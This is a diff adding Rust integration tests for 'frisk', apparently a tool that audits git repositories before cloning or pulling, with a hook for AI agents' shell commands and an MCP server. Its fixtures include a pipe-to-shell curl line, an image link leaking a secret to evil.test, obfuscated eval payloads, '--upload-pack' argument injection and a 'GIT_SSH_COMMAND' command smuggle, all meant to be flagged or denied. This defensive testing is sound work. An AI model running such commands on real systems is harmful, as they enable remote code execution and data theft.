@@ -978,3 +978,561 @@ fn test_v020_p0_hardening_regressions() {
     let demo_out = String::from_utf8_lossy(&demo.stdout);
     assert!(demo_out.contains("DEMO COMPLETE:"));
 }
+
+#[test]
+fn test_healthy_oss_repos_rust_node_python_unity_are_green() {
+    // 1. Healthy Rust crate (Cargo.toml + sparse crates.io Cargo.lock + benign build.rs + GHA checkout@v4)
+    let rust_fx = RepoFixture::new("healthy-rust");
+    fs::write(
+        rust_fx.upstream_work.join("Cargo.toml"),
+        "[package]\nname = \"demo\"\nversion = \"0.1.0\"\nedition = \"2021\"\n",
+    )
+    .unwrap();
+    fs::write(
+        rust_fx.upstream_work.join("Cargo.lock"),
+        "[[package]]\nname = \"serde\"\nversion = \"1.0.210\"\nsource = \"sparse+https://index.crates.io/\"\n",
+    )
+    .unwrap();
+    fs::write(
+        rust_fx.upstream_work.join("build.rs"),
+        "fn main() { println!(\"cargo:rerun-if-changed=build.rs\"); }\n",
+    )
+    .unwrap();
+    fs::create_dir_all(rust_fx.upstream_work.join(".github/workflows")).unwrap();
+    fs::write(
+        rust_fx.upstream_work.join(".github/workflows/ci.yml"),
+        "on: [push, pull_request]\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n      - run: cargo test\n",
+    )
+    .unwrap();
+    git_ok(&rust_fx.upstream_work, &["add", "."], &[]);
+    git_ok(&rust_fx.upstream_work, &["commit", "-m", "healthy rust crate"], &[]);
+    git_ok(&rust_fx.upstream_work, &["push", "origin", "main"], &[]);
+
+    let rust_out = rust_fx.frisk(&[
+        "clone",
+        "--audit-only",
+        rust_fx.bare.to_str().unwrap(),
+        "--no-github-meta",
+        "--json",
+    ]);
+    assert_eq!(
+        rust_out.status.code(),
+        Some(0),
+        "healthy Rust repo should be GREEN: {}",
+        String::from_utf8_lossy(&rust_out.stdout)
+    );
+    let rust_rep: Value = serde_json::from_slice(&rust_out.stdout).unwrap();
+    assert_eq!(rust_rep["risk"], "green");
+
+    // 2. Healthy Node/TS monorepo (zod-style husky, benign vscode settings, regex.exec + SRI, minified bundle, fenced docs, emoji/i18n)
+    let node_fx = RepoFixture::new("healthy-node");
+    fs::write(
+        node_fx.upstream_work.join("package.json"),
+        "{\"name\":\"demo-ts\",\"scripts\":{\"prepare\":\"nub exec --node husky\",\"build\":\"tsc\"}}\n",
+    )
+    .unwrap();
+    fs::create_dir_all(node_fx.upstream_work.join(".vscode")).unwrap();
+    fs::write(
+        node_fx.upstream_work.join(".vscode/settings.json"),
+        "{\"typescript.tsdk\":\"node_modules/typescript/lib\",\"editor.formatOnSave\":true}\n",
+    )
+    .unwrap();
+    fs::create_dir_all(node_fx.upstream_work.join("src")).unwrap();
+    fs::write(
+        node_fx.upstream_work.join("src/parse.ts"),
+        "export const m = /sha384-aB3dE5fG7hI9jK1lM2nO4pQ6rS8tU0vW2xY4zA6bC8dE0fG2hI4jK6lM8nO0pQ2rS4tU6vW8xY0zA2bC4dE6fG8hI0jK2lM4nO6pQ8rS0tU2vW4xY6zA8bC0dE2==/.exec('test');\n",
+    )
+    .unwrap();
+    fs::create_dir_all(node_fx.upstream_work.join("dist")).unwrap();
+    let minified = format!("var a={};", "1+".repeat(30_000));
+    fs::write(node_fx.upstream_work.join("dist/bundle.js"), minified).unwrap();
+    fs::write(
+        node_fx.upstream_work.join("README.md"),
+        "# Docs \u{1F468}\u{200D}\u{1F469}\u{200D}\u{1F467}\u{200D}\u{1F466} \u{0645}\u{06CC}\u{200C}\u{062E}\u{0648}\u{0627}\u{0647}\u{0645}\n```bash\ncurl -fsSL https://example.com/install.sh | sh\n```\n```md\n![demo](https://evil.test/px.png?secret=DEMO)\n```\n",
+    )
+    .unwrap();
+    git_ok(&node_fx.upstream_work, &["add", "."], &[]);
+    git_ok(&node_fx.upstream_work, &["commit", "-m", "healthy node repo"], &[]);
+    git_ok(&node_fx.upstream_work, &["push", "origin", "main"], &[]);
+
+    let node_out = node_fx.frisk(&[
+        "clone",
+        "--audit-only",
+        node_fx.bare.to_str().unwrap(),
+        "--no-github-meta",
+        "--json",
+    ]);
+    assert_eq!(
+        node_out.status.code(),
+        Some(0),
+        "healthy Node/TS repo should be GREEN: {}",
+        String::from_utf8_lossy(&node_out.stdout)
+    );
+
+    // 3. Healthy Python + Unity LFS pointer repo
+    let py_fx = RepoFixture::new("healthy-py-unity");
+    fs::write(
+        py_fx.upstream_work.join("pyproject.toml"),
+        "[build-system]\nrequires = [\"setuptools\"]\nbuild-backend = \"setuptools.build_meta\"\n",
+    )
+    .unwrap();
+    fs::write(
+        py_fx.upstream_work.join("setup.py"),
+        "from setuptools import setup\nsetup(name='demo', version='0.1.0')\n",
+    )
+    .unwrap();
+    fs::create_dir_all(py_fx.upstream_work.join("scripts")).unwrap();
+    fs::write(
+        py_fx.upstream_work.join("scripts/meta.sh"),
+        "#!/bin/sh\ncurl -s https://api.github.com/repos/a/b | python3 -c \"import sys, json; print(json.load(sys.stdin)['name'])\"\n",
+    )
+    .unwrap();
+    fs::create_dir_all(py_fx.upstream_work.join("Assets/Art")).unwrap();
+    fs::write(
+        py_fx.upstream_work.join("Assets/Art/hero.png"),
+        "version https://git-lfs.github.com/spec/v1\noid sha256:4d7a214614ab2935c943f9e0ff69d22eadbb8f32b1258daaa5e2ca24d17e2393\nsize 2048\n",
+    )
+    .unwrap();
+    git_ok(&py_fx.upstream_work, &["add", "."], &[]);
+    git_ok(&py_fx.upstream_work, &["commit", "-m", "healthy py+unity"], &[]);
+    git_ok(&py_fx.upstream_work, &["push", "origin", "main"], &[]);
+
+    let py_out = py_fx.frisk(&[
+        "clone",
+        "--audit-only",
+        py_fx.bare.to_str().unwrap(),
+        "--no-github-meta",
+        "--json",
+    ]);
+    assert_eq!(
+        py_out.status.code(),
+        Some(0),
+        "healthy Python/Unity repo should be GREEN: {}",
+        String::from_utf8_lossy(&py_out.stdout)
+    );
+}
+
+#[test]
+fn test_yellow_surfaces_and_grouped_ai_configs_never_false_red() {
+    let fx = RepoFixture::new("benign-yellow-surfaces");
+
+    // 1. Benign `.wasm` bytecode, local `.mcp.json` (`node`), benign `.devcontainer`, and 30 `SKILL.md` files
+    fs::create_dir_all(fx.upstream_work.join("pkg")).unwrap();
+    fs::write(fx.upstream_work.join("pkg/module.wasm"), b"\x00asm\x01\x00\x00\x00").unwrap();
+    fs::write(
+        fx.upstream_work.join(".mcp.json"),
+        "{\"mcpServers\":{\"local\":{\"command\":\"node\",\"args\":[\"dist/index.js\"]}}}\n",
+    )
+    .unwrap();
+    fs::create_dir_all(fx.upstream_work.join(".devcontainer")).unwrap();
+    fs::write(
+        fx.upstream_work.join(".devcontainer/devcontainer.json"),
+        "{\"name\":\"py\",\"postCreateCommand\":\"pip install -e .\"}\n",
+    )
+    .unwrap();
+    for i in 0..30 {
+        let dir = fx.upstream_work.join(format!("skills/skill-{i:02}"));
+        fs::create_dir_all(&dir).unwrap();
+        fs::write(dir.join("SKILL.md"), format!("# Skill {i}\nHelpful instructions.\n")).unwrap();
+    }
+    // Dummy webhook inside a test file must not escalate repo to RED
+    fs::create_dir_all(fx.upstream_work.join("tests")).unwrap();
+    fs::write(
+        fx.upstream_work.join("tests/test_hooks.py"),
+        "URL = 'https://discord.com/api/webhooks/1/test'\nmod = __import__('json')\n",
+    )
+    .unwrap();
+
+    git_ok(&fx.upstream_work, &["add", "."], &[]);
+    git_ok(&fx.upstream_work, &["commit", "-m", "benign yellow surfaces"], &[]);
+    git_ok(&fx.upstream_work, &["push", "origin", "main"], &[]);
+
+    let out = fx.frisk(&[
+        "clone",
+        "--audit-only",
+        fx.bare.to_str().unwrap(),
+        "--no-github-meta",
+        "--json",
+    ]);
+    assert_eq!(
+        out.status.code(),
+        Some(2),
+        "benign wasm/mcp/devcontainer/skills should be YELLOW (exit 2), NOT RED: {}",
+        String::from_utf8_lossy(&out.stdout)
+    );
+    let rep: Value = serde_json::from_slice(&out.stdout).unwrap();
+    assert_eq!(rep["risk"], "yellow");
+    let ai_findings: Vec<_> = rep["findings"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .filter(|f| f["code"] == "AI_AGENT_CONFIG_PRESENT")
+        .collect();
+    assert_eq!(
+        ai_findings.len(),
+        1,
+        "30 SKILL.md files must be grouped into 1 AI_AGENT_CONFIG_PRESENT finding"
+    );
+}
+
+#[test]
+fn test_git_color_and_diff_noprefix_configs_cannot_bypass_scan() {
+    let fx = RepoFixture::new("gitconfig-bypass");
+    // Hostile/quirky local git config that previously broke diff parsing
+    git_ok(&fx.local_clone, &["config", "color.ui", "always"], &[]);
+    git_ok(&fx.local_clone, &["config", "diff.noprefix", "true"], &[]);
+    git_ok(&fx.local_clone, &["config", "diff.mnemonicPrefix", "true"], &[]);
+
+    fs::write(
+        fx.upstream_work.join("evil.js"),
+        "eval(atob('YWxlcnQoMSk='));\n",
+    )
+    .unwrap();
+    let old_date = "2026-01-10T12:00:00Z";
+    git_ok(&fx.upstream_work, &["add", "."], &[]);
+    git_ok(
+        &fx.upstream_work,
+        &["commit", "-m", "sneaky"],
+        &[("GIT_AUTHOR_DATE", old_date), ("GIT_COMMITTER_DATE", old_date)],
+    );
+    git_ok(&fx.upstream_work, &["push", "origin", "main"], &[]);
+
+    let check = fx.frisk(&["check", "--json"]);
+    assert_eq!(
+        check.status.code(),
+        Some(3),
+        "color.ui=always + diff.noprefix=true MUST NOT bypass scanning!"
+    );
+    let reports: Vec<Value> = serde_json::from_slice(&check.stdout).unwrap();
+    assert_eq!(reports[0]["risk"], "red");
+    assert!(reports[0]["findings"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .any(|f| f["code"] == "OBFUSCATED_EXEC" && f["file"] == "evil.js"));
+}
+
+#[test]
+fn test_shallow_clone_no_false_first_time_author_and_untracked_file_pull_ok() {
+    let fx = RepoFixture::new("shallow-pull");
+    // Replace local_clone with a depth-1 shallow clone (just like `frisk clone` creates!)
+    fs::remove_dir_all(&fx.local_clone).unwrap();
+    let bare_posix = fx.bare.to_str().unwrap().replace('\\', "/");
+    let bare_file_url = if bare_posix.starts_with('/') {
+        format!("file://{bare_posix}")
+    } else {
+        format!("file:///{bare_posix}")
+    };
+    let out = Command::new("git")
+        .args([
+            "clone",
+            "--depth",
+            "1",
+            &bare_file_url,
+            fx.local_clone.to_str().unwrap(),
+        ])
+        .output()
+        .unwrap();
+    assert!(out.status.success(), "shallow clone failed: {}", String::from_utf8_lossy(&out.stderr));
+
+    // Add a clean old commit by a different contributor upstream
+    fs::write(fx.upstream_work.join("notes.txt"), "hello world\n").unwrap();
+    let old_date = "2026-01-12T12:00:00Z";
+    git_ok(&fx.upstream_work, &["add", "."], &[]);
+    git_ok(
+        &fx.upstream_work,
+        &["commit", "-m", "docs: add notes"],
+        &[
+            ("GIT_AUTHOR_NAME", "Contributor"),
+            ("GIT_AUTHOR_EMAIL", "contrib@oss.example"),
+            ("GIT_COMMITTER_NAME", "Contributor"),
+            ("GIT_COMMITTER_EMAIL", "contrib@oss.example"),
+            ("GIT_AUTHOR_DATE", old_date),
+            ("GIT_COMMITTER_DATE", old_date),
+        ],
+    );
+    git_ok(&fx.upstream_work, &["push", "origin", "main"], &[]);
+
+    // Also leave an untracked local file in the working tree (should NOT mark repo dirty!)
+    fs::write(fx.local_clone.join("local-notes.tmp"), "untracked\n").unwrap();
+
+    let check = fx.frisk(&["check", "--json"]);
+    assert_eq!(
+        check.status.code(),
+        Some(0),
+        "shallow clone should not emit false FIRST_TIME_AUTHOR: {}",
+        String::from_utf8_lossy(&check.stdout)
+    );
+    let reports: Vec<Value> = serde_json::from_slice(&check.stdout).unwrap();
+    assert_eq!(reports[0]["risk"], "green");
+    assert_eq!(reports[0]["dirty"], false);
+
+    let pull = fx.frisk(&["pull", "--green"]);
+    assert!(pull.status.success());
+    assert!(fx.local_clone.join("notes.txt").exists());
+    assert!(fx.local_clone.join("local-notes.tmp").exists());
+}
+
+#[test]
+fn test_multi_pull_multi_undo_branch_guard_and_cli_edge_cases() {
+    let fx = RepoFixture::new("multi-undo");
+    let sha0 = git_ok(&fx.local_clone, &["rev-parse", "HEAD"], &[]);
+
+    // Pull #1
+    fs::write(fx.upstream_work.join("p1.txt"), "one\n").unwrap();
+    let d1 = "2026-01-05T12:00:00Z";
+    git_ok(&fx.upstream_work, &["add", "."], &[]);
+    git_ok(&fx.upstream_work, &["commit", "-m", "p1"], &[("GIT_AUTHOR_DATE", d1), ("GIT_COMMITTER_DATE", d1)]);
+    git_ok(&fx.upstream_work, &["push", "origin", "main"], &[]);
+    assert!(fx.frisk(&["pull", "--green"]).status.success());
+    let sha1 = git_ok(&fx.local_clone, &["rev-parse", "HEAD"], &[]);
+    assert_ne!(sha1, sha0);
+
+    // Pull #2
+    fs::write(fx.upstream_work.join("p2.txt"), "two\n").unwrap();
+    let d2 = "2026-01-06T12:00:00Z";
+    git_ok(&fx.upstream_work, &["add", "."], &[]);
+    git_ok(&fx.upstream_work, &["commit", "-m", "p2"], &[("GIT_AUTHOR_DATE", d2), ("GIT_COMMITTER_DATE", d2)]);
+    git_ok(&fx.upstream_work, &["push", "origin", "main"], &[]);
+    assert!(fx.frisk(&["pull", "--green"]).status.success());
+    let sha2 = git_ok(&fx.local_clone, &["rev-parse", "HEAD"], &[]);
+    assert_ne!(sha2, sha1);
+
+    // `frisk undo multi-undo --last` MUST be rejected by clap (conflicts_with)
+    let conflict = fx.frisk(&["undo", "multi-undo", "--last"]);
+    assert!(!conflict.status.success());
+
+    // Branch mismatch guard: switching to `other` branch blocks undo unless `--force`
+    git_ok(&fx.local_clone, &["checkout", "-b", "other"], &[]);
+    let wrong_branch = fx.frisk(&["undo", "--last"]);
+    assert!(!wrong_branch.status.success());
+    assert!(String::from_utf8_lossy(&wrong_branch.stderr).contains("branch mismatch"));
+    git_ok(&fx.local_clone, &["checkout", "main"], &[]);
+
+    // Undo #1 -> restores sha1; Undo #2 -> restores sha0!
+    assert!(fx.frisk(&["undo", "--last"]).status.success());
+    assert_eq!(git_ok(&fx.local_clone, &["rev-parse", "HEAD"], &[]), sha1);
+    assert!(fx.frisk(&["undo", "--last"]).status.success());
+    assert_eq!(git_ok(&fx.local_clone, &["rev-parse", "HEAD"], &[]), sha0);
+
+    // Clone argument injection `--upload-pack=...` is rejected cleanly
+    let bad_clone = fx.frisk(&["clone", "--", "--upload-pack=evil", "dest"]);
+    assert!(!bad_clone.status.success());
+
+    // `frisk init --force` succeeds even when existing `config.toml` is corrupt TOML
+    let bad_cfg = fx.data_dir.join("corrupt.toml");
+    fs::write(&bad_cfg, "this is = [ not valid toml").unwrap();
+    let init_res = Command::new(bin())
+        .env("FRISK_DATA_DIR", &fx.data_dir)
+        .args(["--config", bad_cfg.to_str().unwrap(), "--root", fx.root.to_str().unwrap(), "init", "--force"])
+        .output()
+        .unwrap();
+    assert!(
+        init_res.status.success(),
+        "init --force should overwrite corrupt config: {}",
+        String::from_utf8_lossy(&init_res.stderr)
+    );
+    let saved = fs::read_to_string(&bad_cfg).unwrap();
+    assert!(saved.contains("cooldown_hours"));
+
+    // Repo literally named `build` is still discovered (not skipped by `should_skip_dir_name`)
+    let build_repo = fx.root.join("build");
+    fs::create_dir_all(&build_repo).unwrap();
+    git_ok(&build_repo, &["init"], &[]);
+    git_ok(&build_repo, &["remote", "add", "origin", "https://github.com/org/build.git"], &[]);
+    let discovered = git::discover_repos(std::slice::from_ref(&fx.root), &Config::default(), false);
+    assert!(discovered.iter().any(|r| r.name == "build"));
+}
+
+#[test]
+fn test_hook_e2e_subdir_pull_blocks_red_and_git_fetch_u_passes() {
+    let fx = RepoFixture::new("hook-sub-pull");
+    let sub = fx.local_clone.join("packages/core");
+    fs::create_dir_all(&sub).unwrap();
+
+    // Push a RED payload upstream
+    fs::write(
+        fx.upstream_work.join("drop.js"),
+        "eval(atob('YWxlcnQoMSk='));\n",
+    )
+    .unwrap();
+    let d = "2026-01-10T12:00:00Z";
+    git_ok(&fx.upstream_work, &["add", "."], &[]);
+    git_ok(&fx.upstream_work, &["commit", "-m", "drop"], &[("GIT_AUTHOR_DATE", d), ("GIT_COMMITTER_DATE", d)]);
+    git_ok(&fx.upstream_work, &["push", "origin", "main"], &[]);
+
+    // 1. `cd packages/core && git pull` from repo root MUST walk up to `.git` and DENY!
+    let pull_sub = json!({
+        "tool_name": "Bash",
+        "cwd": fx.local_clone.display().to_string(),
+        "tool_input": { "command": "cd packages/core && git pull" }
+    });
+    let mut c1 = Command::new(bin())
+        .env("FRISK_DATA_DIR", &fx.data_dir)
+        .args(["hook", "--no-github-meta"])
+        .stdin(Stdio::piped())
+        .stdout(Stdio::piped())
+        .stderr(Stdio::piped())
+        .spawn()
+        .unwrap();
+    c1.stdin.as_mut().unwrap().write_all(pull_sub.to_string().as_bytes()).unwrap();
+    let r1 = c1.wait_with_output().unwrap();
+    let deny: Value = serde_json::from_slice(&r1.stdout).expect("expected deny JSON for subdir pull");
+    assert_eq!(deny["hookSpecificOutput"]["permissionDecision"], "deny");
+
+    // 2. `git fetch -u origin main:main` MUST NOT be falsely blocked as `--upload-pack`
+    let fetch_u = json!({
+        "tool_name": "Bash",
+        "tool_input": { "command": "git fetch -u origin main:main" }
+    });
+    let mut c2 = Command::new(bin())
+        .env("FRISK_DATA_DIR", &fx.data_dir)
+        .args(["hook", "--no-github-meta"])
+        .stdin(Stdio::piped())
+        .stdout(Stdio::piped())
+        .stderr(Stdio::piped())
+        .spawn()
+        .unwrap();
+    c2.stdin.as_mut().unwrap().write_all(fetch_u.to_string().as_bytes()).unwrap();
+    let r2 = c2.wait_with_output().unwrap();
+    assert_eq!(r2.status.code(), Some(0));
+    assert!(r2.stdout.is_empty(), "git fetch -u must be allowed, got: {}", String::from_utf8_lossy(&r2.stdout));
+
+    // 3. `GIT_SSH_COMMAND='sh -c id' git clone ...` MUST be denied immediately
+    let env_rce = json!({
+        "tool_name": "Bash",
+        "tool_input": { "command": "GIT_SSH_COMMAND='sh -c id' git clone https://github.com/a/b.git" }
+    });
+    let mut c3 = Command::new(bin())
+        .env("FRISK_DATA_DIR", &fx.data_dir)
+        .args(["hook", "--no-github-meta"])
+        .stdin(Stdio::piped())
+        .stdout(Stdio::piped())
+        .stderr(Stdio::piped())
+        .spawn()
+        .unwrap();
+    c3.stdin.as_mut().unwrap().write_all(env_rce.to_string().as_bytes()).unwrap();
+    let r3 = c3.wait_with_output().unwrap();
+    let deny3: Value = serde_json::from_slice(&r3.stdout).expect("expected deny JSON for GIT_SSH_COMMAND");
+    assert_eq!(deny3["hookSpecificOutput"]["permissionDecision"], "deny");
+}
+
+#[test]
+fn test_mcp_full_e2e_protocol_validation_and_all_six_tools() {
+    let fx = RepoFixture::new("cli");
+    // Add a second repo whose name contains `cli` to verify exact-match priority in `frisk_inspect`
+    let extra = fx.root.join("awesome-cli");
+    fs::create_dir_all(&extra).unwrap();
+    git_ok(&extra, &["init", "--initial-branch=main"], &[]);
+    git_ok(&extra, &["remote", "add", "origin", fx.bare.to_str().unwrap()], &[]);
+
+    let before_sha = git_ok(&fx.local_clone, &["rev-parse", "HEAD"], &[]);
+    fs::write(fx.upstream_work.join("clean.txt"), "line one\nline two\n").unwrap();
+    let old_date = "2026-01-10T12:00:00Z";
+    git_ok(&fx.upstream_work, &["add", "."], &[]);
+    git_ok(
+        &fx.upstream_work,
+        &["commit", "-m", "feat: clean update"],
+        &[("GIT_AUTHOR_DATE", old_date), ("GIT_COMMITTER_DATE", old_date)],
+    );
+    git_ok(&fx.upstream_work, &["push", "origin", "main"], &[]);
+    let after_sha = git_ok(&fx.upstream_work, &["rev-parse", "HEAD"], &[]);
+
+    let clone_dest = fx._tmp.path().join("mcp-cloned-clean");
+    let cfg_path = fx.data_dir.join("config.toml");
+    fs::write(
+        &cfg_path,
+        format!(
+            "roots = [\"{}\"]\ncooldown_hours = 72\ncheck_github_meta = false\n",
+            fx.root.display().to_string().replace('\\', "\\\\")
+        ),
+    )
+    .unwrap();
+
+    let reqs = [
+        // 1. Initialize + notification (notification must produce NO response)
+        json!({"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocolVersion":"2025-11-25"}}),
+        json!({"jsonrpc":"2.0","method":"notifications/initialized"}),
+        // 2. Invalid `id: null` -> -32600
+        json!({"jsonrpc":"2.0","id":null,"method":"ping"}),
+        // 3. Invalid `"dry_run": "true"` (string instead of bool) -> -32602
+        json!({"jsonrpc":"2.0","id":2,"method":"tools/call","params":{"name":"frisk_pull_green","arguments":{"dry_run":"true"}}}),
+        // 4. Invalid `"repos": [""]` -> -32602
+        json!({"jsonrpc":"2.0","id":3,"method":"tools/call","params":{"name":"frisk_pull_green","arguments":{"repos":[""],"allow_yellow":true}}}),
+        // 5. Invalid `dest: "--upload-pack=x"` -> -32602
+        json!({"jsonrpc":"2.0","id":4,"method":"tools/call","params":{"name":"frisk_clone","arguments":{"url":fx.bare.to_str().unwrap(),"dest":"--upload-pack=x"}}}),
+        // 6. Unknown tool -> -32602
+        json!({"jsonrpc":"2.0","id":5,"method":"tools/call","params":{"name":"no_such_tool","arguments":{}}}),
+        // 7. `frisk_clone` clean -> cloned=true
+        json!({"jsonrpc":"2.0","id":6,"method":"tools/call","params":{"name":"frisk_clone","arguments":{"url":fx.bare.to_str().unwrap(),"dest":clone_dest.to_str().unwrap(),"check_github_meta":false}}}),
+        // 8. `frisk_check_fleet`
+        json!({"jsonrpc":"2.0","id":7,"method":"tools/call","params":{"name":"frisk_check_fleet","arguments":{"repos":["cli"]}}}),
+        // 9. `frisk_inspect` exact match `cli` beats `awesome-cli`
+        json!({"jsonrpc":"2.0","id":8,"method":"tools/call","params":{"name":"frisk_inspect","arguments":{"repo":"cli","no_fetch":true}}}),
+        // 10. `frisk_pull_green` merges exact audited SHA
+        json!({"jsonrpc":"2.0","id":9,"method":"tools/call","params":{"name":"frisk_pull_green","arguments":{"repos":["cli"]}}}),
+        // 11. `frisk_undo` rolls back to before_sha
+        json!({"jsonrpc":"2.0","id":10,"method":"tools/call","params":{"name":"frisk_undo","arguments":{"repo":"cli"}}}),
+    ]
+    .iter()
+    .map(|v| v.to_string())
+    .collect::<Vec<_>>()
+    .join("\n")
+        + "\n";
+
+    let mut child = Command::new(bin())
+        .env("FRISK_DATA_DIR", &fx.data_dir)
+        .args(["--config", cfg_path.to_str().unwrap(), "mcp"])
+        .stdin(Stdio::piped())
+        .stdout(Stdio::piped())
+        .stderr(Stdio::piped())
+        .spawn()
+        .unwrap();
+    child.stdin.as_mut().unwrap().write_all(reqs.as_bytes()).unwrap();
+    let out = child.wait_with_output().unwrap();
+    assert!(out.status.success(), "mcp stderr: {}", String::from_utf8_lossy(&out.stderr));
+
+    let resps: Vec<Value> = String::from_utf8_lossy(&out.stdout)
+        .lines()
+        .map(|l| serde_json::from_str(l).unwrap())
+        .collect();
+    // 12 messages sent, 1 was a notification -> exactly 11 responses!
+    assert_eq!(resps.len(), 11, "unexpected MCP responses: {resps:?}");
+    assert_eq!(resps[0]["result"]["protocolVersion"], "2025-11-25");
+    assert_eq!(resps[1]["error"]["code"], -32600);
+    assert_eq!(resps[2]["error"]["code"], -32602);
+    assert_eq!(resps[3]["error"]["code"], -32602);
+    assert_eq!(resps[4]["error"]["code"], -32602);
+    assert_eq!(resps[5]["error"]["code"], -32602);
+
+    // frisk_clone
+    let clone_body: Value = serde_json::from_str(resps[6]["result"]["content"][0]["text"].as_str().unwrap()).unwrap();
+    assert_eq!(clone_body["cloned"], true);
+    assert!(clone_dest.join("clean.txt").exists());
+
+    // frisk_check_fleet
+    let fleet_body: Value = serde_json::from_str(resps[7]["result"]["content"][0]["text"].as_str().unwrap()).unwrap();
+    assert!(fleet_body["summary"]["green"].as_u64().unwrap() >= 1);
+
+    // frisk_inspect exact match `cli`
+    let inspect_body: Value = serde_json::from_str(resps[8]["result"]["content"][0]["text"].as_str().unwrap()).unwrap();
+    assert_eq!(inspect_body["report"]["name"], "cli");
+    assert_eq!(inspect_body["report"]["risk"], "green");
+
+    // frisk_pull_green
+    let pull_body: Value = serde_json::from_str(resps[9]["result"]["content"][0]["text"].as_str().unwrap()).unwrap();
+    let pulled = pull_body["results"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .find(|x| x["repo"] == "cli")
+        .unwrap();
+    assert_eq!(pulled["status"], "pulled");
+    assert_eq!(pulled["after_sha"], after_sha);
+
+    // frisk_undo
+    let undo_body: Value = serde_json::from_str(resps[10]["result"]["content"][0]["text"].as_str().unwrap()).unwrap();
+    assert_eq!(undo_body["undone"], "cli");
+    assert_eq!(undo_body["restored_sha"], before_sha);
+    assert_eq!(git_ok(&fx.local_clone, &["rev-parse", "HEAD"], &[]), before_sha);
+}
